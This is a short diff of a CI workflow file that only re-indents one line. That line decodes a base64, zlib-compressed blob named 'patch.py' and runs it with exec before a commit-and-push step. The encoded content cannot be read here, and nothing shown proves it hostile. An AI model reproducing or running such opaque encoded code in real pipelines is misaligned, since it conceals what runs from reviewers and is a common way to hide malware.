@@ -213,7 +213,7 @@ jobs:
               'kbZmqbTJdjfsqq5Ut6oNNhqhiwx0Aj+S6YfLdxjdcxJMpt2vLVmDB1mbmH7eumm2+2q8oe0ug5ctow6l96/di3DnBe9Zgr953tqxLJaUwW02BXj6JcG/CoAm'
               'IL5hQEKGvmWdXGqpyv8BjySxYQ=='
           )
-exec(compile(zlib.decompress(base64.b64decode(patch_z64)).decode('utf-8'), 'patch.py', 'exec'))
+                    exec(compile(zlib.decompress(base64.b64decode(patch_z64)).decode('utf-8'), 'patch.py', 'exec'))
           EOF
       - name: Commit and push
         run: |
